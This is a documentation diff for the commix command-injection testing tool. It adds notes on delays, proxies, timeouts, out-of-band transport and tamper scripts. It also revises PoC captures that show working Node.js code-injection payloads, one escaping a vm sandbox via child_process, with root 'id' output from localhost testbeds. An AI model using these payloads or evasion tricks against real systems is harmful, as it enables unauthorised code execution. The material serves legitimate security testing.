@@ -284,6 +284,11 @@ Options:
 
 Below is an exhaustive breakdown of all options and switches together with examples.
 
+> [!NOTE]
+> Example outputs are captures from the build that was current when each was written. The number of
+> HTTP(S) requests, the payload tokens and the paths a payload writes to change between builds and
+> between installations of the same target.
+
 ## Contents
 
 - [General options](#general-options)
@@ -1279,6 +1284,9 @@ This option helps when the application state changes after each injection attemp
 python commix.py --url="http://commix-testbed/scenarios/stateful/url_reload.php" --data="addr=127.0.0.1" --url-reload
 ```
 
+> [!NOTE]
+> Each reload comes 5 seconds after the payload, or after the delay where that is longer: a `--time-sec` above 5, or the doubled delay `--tor` and `--unstable` set, makes every reload wait that long.
+
 ### Parse target(s) from proxy log file
 Option: `-l LOGFILE`
 
@@ -2069,6 +2077,7 @@ An `HTTP` proxy is named on each request. A `SOCKS` one is spoken by the socket 
 
 > [!NOTE]
 > - `SOCKS4` resolves names on this host rather than at the proxy, so the target's name is asked for in plain sight. commix says so once when that scheme is given; `socks5` resolves at the far end and does not.
+> - An `https` proxy is reached over plain HTTP all the same - what it is sent, `--proxy-cred` included, travels to it unencrypted. commix says so once when that scheme is given.
 > - A proxy given without a scheme is read as an `HTTP` one, and a scheme that is none of the four ends the run rather than being guessed at.
 
 ```bash
@@ -2086,6 +2095,7 @@ This option enables commix to route its HTTP requests through the Tor network, e
 
 > [!NOTE]
 > - This option requires Tor service to be running.
+> - Answers over Tor arrive later, so the delay the time-related techniques wait for is doubled, unless `--time-sec` was given. The results-based and file-based techniques read their answer rather than time it, and are not held back by that delay, except before a `--url-reload` reload.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor 
@@ -2353,6 +2363,7 @@ During the tests, a request the target does not answer in time is sent again as 
 > - How many requests were dropped this way is said once, at the end of the run.
 > - A timeout on the first connection to the target still ends the run, with or without this switch.
 > - A request skipped this way is not read as a delay by a time-based technique: the time it took is the timeout's own length, not the target's, and no result is taken from it.
+> - Fifteen requests in a row that the target does not answer in time make commix ask whether to go on, with `[y/N]`; a batch run answers no and skips the target. Any answer from the target starts the count again, and the question is asked once per target; with `--crawl`, each crawled URL is a target of its own. Requests whose lateness is expected are not counted: those of the time-related techniques (time-based and tempfile-based), whose own delay is what they measure, out-of-band payloads, bind or reverse shell connections, and links `--crawl` could not fetch while looking for targets.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-timeouts
@@ -2636,6 +2647,7 @@ GET /scenarios/stateful/unencoded.php?addr=GUZ;echo${IFS}UUXZCS... HTTP/1.1
 
 > [!NOTE]
 > - On a URL-encoded form the payloads go unencoded while the form's Content-Type is kept; commix says so once, since the target's form parser then reads a payload's `&`, `+` or `%` as its own.
+> - In a query string the same holds: the target decodes it as written, so a payload's `+` arrives as a space and its `&` or `%` as the query's own. commix says so once per target.
 
 ### Skip safe encoding of payload data for SOAP/XML
 Switch: `--skip-xmlencode`
@@ -3558,6 +3570,7 @@ Given on its own it covers every language that is supported - currently `php`, `
 > - Every technique reaches the code injection sink, so `--eval` on its own tests all of them - results-based and blind code injection - and the out-of-band channel carries whichever sink it is given too.
 > - Naming none probes each supported language in turn, stopping at the first that answers, because nothing the target says identifies which language is evaluating the string. Where the heuristic recognises one, the techniques that follow speak that one rather than searching again - so the cost of the sweep is paid once, in the heuristic, and not again per technique.
 > - When the heuristic test sees a parameter reaching such a function and this switch was not given, commix says so and asks whether to test for it; answering no carries on with the command injection tests. Answering yes tests that parameter for code injection, and any later one the heuristic sees reaching such a function too, without asking again; every other parameter is still tested for command injection.
+> - What the heuristic test takes as a sign of such a sink is the language itself answering its probe - its version, or its own error about the probe (e.g. Nashorn's `ReferenceError`). A shell's error is not one, and neither is an application failing to read the value as a number before any language saw it (e.g. Python's `ValueError: invalid literal` from `int()`).
 > - A shell reads a command substitution the same way an evaluated language does, so a parameter that only reaches a shell can still answer a code injection payload. Where the parameter proves injectable and nothing identified an evaluation sink, commix says so and suggests re-running without the switch, which tells the two apart.
 > - `--technique="e"` selected this before the switch existed; it is no longer accepted, and this switch replaces it.
 > - Some [tamper scripts](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts) apply to an evaluation sink alone, rewriting the function a payload calls rather than the command it runs - `phphexname`, `phpconcat` and `phpserverheaders` for `PHP`, `pyhexname` for `Python`. They are skipped where the sink is a shell.
@@ -3686,11 +3699,11 @@ python commix.py --url="http://localhost:8087/" --data="user=test" --eval=javasc
 
 **PoC (verified against `http://localhost:8087`):**
 ```text
-Identified the following injection point(s) with a total of 15 HTTP(S) requests:
+Identified the following injection point(s) with a total of 14 HTTP(S) requests:
 Parameter: user (POST)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: test'+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo $((97+84))").toString()+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo UECZOO").toString()+'
+ * Payload: test'+require("child_process").spawnSync("echo HGQECS",{shell:true}).stdout.toString()+require("child_process").spawnSync("echo $((33+91))",{shell:true}).stdout.toString()+require("child_process").spawnSync("echo HGQECS",{shell:true}).stdout.toString()+require("child_process").spawnSync("echo HGQECS",{shell:true}).stdout.toString()+'
 Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
@@ -3709,11 +3722,11 @@ python commix.py --url="http://localhost:8087/vm-sandbox" --data="rule=0" --eval
 
 **PoC (verified against `http://localhost:8087`):**
 ```text
-Identified the following injection point(s) with a total of 24 HTTP(S) requests:
+Identified the following injection point(s) with a total of 25 HTTP(S) requests:
 Parameter: rule (POST)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: 0+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo $((24+60))").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()
+ * Payload: 0+this.constructor.constructor("return process")().mainModule.require("child_process").spawnSync("echo GUPYQI",{shell:true}).stdout.toString()+this.constructor.constructor("return process")().mainModule.require("child_process").spawnSync("echo $((87+6))",{shell:true}).stdout.toString()+this.constructor.constructor("return process")().mainModule.require("child_process").spawnSync("echo GUPYQI",{shell:true}).stdout.toString()+this.constructor.constructor("return process")().mainModule.require("child_process").spawnSync("echo GUPYQI",{shell:true}).stdout.toString()
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
 ```
@@ -3731,11 +3744,11 @@ python commix.py --url="http://localhost:8088/" --data="rule=1" --eval=javascrip
 
 **PoC (verified against `http://localhost:8088`):**
 ```text
-Identified the following injection point(s) with a total of 24 HTTP(S) requests:
+Identified the following injection point(s) with a total of 25 HTTP(S) requests:
 Parameter: rule (POST)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: 1+(function(m){if(m=="child_process")return{execSync:function(c){ ... }};if(m=="fs")return{readFileSync:function(p){ ... }};})("child_process").execSync("echo QTAUEK").toString()+ ...
+ * Payload: 1+(function(m){function x(c){ ... }if(m=="child_process")return{execSync:x,exec:x,spawnSync:function(c){ ... }};if(m=="fs")return{readFileSync:function(p){ ... }};})("child_process").spawnSync("echo ULHUEA",{shell:true}).stdout.toString()+ ...
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=0(root) gid=0(root) groups=0(root)'
 ```
@@ -3923,13 +3936,14 @@ This option specifies the time delay used in timing delay injection payloads to 
 > - A value you set is treated as a floor, not an override. If it is below the minimum safe delay, the safe delay is used instead and a `debug` line reports the value actually in force.
 > - Before the first timing comparison, a baseline of clean response times is sampled so that a delay is judged against the target's normal latency rather than a fixed threshold.
 > - The payloads count the delay in whole seconds, so the option takes a whole number: a fractional value (e.g. `2.5`) is refused on the command line rather than adjusted.
+> - The one place it reaches beyond the time-related techniques is [`--url-reload`](https://github.com/commixproject/commix/wiki/Usage#reload-target-url-on-each-request): the wait before each reload is 5 seconds, or the delay where that is longer.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --time-sec=5
 ```
 
 **PoC:** left unrestricted, all four techniques confirm,
-the value baked straight into the sleep condition of the time-based and file-based payloads:
+the value baked straight into the sleep condition of the time-based payload, and the other three left as they would be without it:
 ```text
 Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: addr (GET)
@@ -4417,7 +4431,7 @@ Option: `--oob-transport=OOB_TRANSPORT`
 
 This option pins the client the payload uses to reach the out-of-band server, instead of letting commix try them in turn. Accepted values are `curl`, `wget`, `python`, `php`, `ruby`, `openssl` and `dns` on Unix-like targets, and `curl`, `dns` and `powershell` on Windows ones.
 
-It is worth setting when the target's egress is already known: `--oob-transport=dns` skips the HTTP clients on a host that only resolves names, and naming an HTTP client skips the rest of the sweep. With a client pinned, commix draws no conclusion about the others, so it does not report them as unreachable.
+It is worth setting when the target's egress is already known: `--oob-transport=dns` skips the HTTP clients on a host that only resolves names, and naming an HTTP client skips the rest of the sweep. With a client pinned, commix draws no conclusion about the others, so it does not report them as unreachable. A pinned client holds for every parameter and every target of the run; without one, each parameter is swept over every client on its own, since the client one parameter answered over says nothing about which one reaches back from the next.
 
 > [!NOTE]
 > - `php` and `ruby` are not tried on every boundary of the sweep the way the others are. A boundary does not change whether a target has a client, and a client tried on each one costs a request every time - so they are asked once a boundary is already confirmed, where a target that has none of the usual clients still needs something that carries output back whole rather than a name at a time. Naming one here asks for it outright.
@@ -5163,7 +5177,7 @@ Replace or remove the space character a signature expects between a command and 
 | `space2plus` | any | Replaces space character (' ') with plus (+) in a given payload. |
 | `cmd2redir` | POSIX shell | Rewrites a user-supplied 'command path' as 'command<>path', folding the one space between them into a redirection operator instead, for a target that lets no whitespace through at all. |
 | `space2brace` | brace expansion | Replaces the space character (' ') with a brace expansion ({a,b}) in a given payload. |
-| `space2ifs` | POSIX shell | Replaces space character (' ') with the internal field separator ($IFS) in a given payload. |
+| `space2ifs` | POSIX shell, not `--interpreter` | Replaces space character (' ') with the internal field separator ($IFS) in a given payload. Refused with `--interpreter`, whose program it would rewrite too. |
 | `space2ifsraw` | POSIX shell | Replaces space character (' ') with '$IFS$9' (no braces, no quotes) in a given payload, for a filter that blocks both at once. |
 | `space2randomblank` | POSIX shell | Replaces every occurrence of the payload's own whitespace with one drawn independently from a small set of equivalents (a tab, `${IFS}`, `$IFS$9`), rather than the one substitute every other `space2*` script settles on for the whole payload. |
 | `space2vtab` | **Windows** | Replaces space character (' ') with vertical tab (%0b) in a given payload. |
@@ -5202,7 +5216,7 @@ Swap what the delay-based techniques ask the shell to wait with.
 
 | Script | Applies to | Description |
 |---|---|---|
-| `sleep2timeout` | time-related only | Replaces 'sleep' with 'timeout' command in a given payload. |
+| `sleep2timeout` | time-related only | Replaces 'sleep' with 'timeout' command in a given payload. A delay of none is written as `true`, and every other delay ends with status 0, as `sleep` does, so a command chained after it still runs. |
 | `sleep2ping` | POSIX shell, time-related only | Replaces 'sleep' with the wait between 'ping' packets in a given payload. |
 | `sleep2usleep` | POSIX shell, time-related only | Replaces 'sleep' with 'usleep' command in a given payload. |
 
@@ -5325,7 +5339,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ### Adjust options for unstable connections
 Switch: `--unstable`
 
-This switch doubles the delay, the retries and the timeout the run works with, which suits a target reached over a connection that drops or answers unevenly.
+This switch doubles the delay, the retries and the timeout the run works with, which suits a target reached over a connection that drops or answers unevenly. The doubled delay is the one the time-related techniques wait for; a results-based or file-based answer, read rather than timed, is not held back by it, except before a `--url-reload` reload.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --unstable
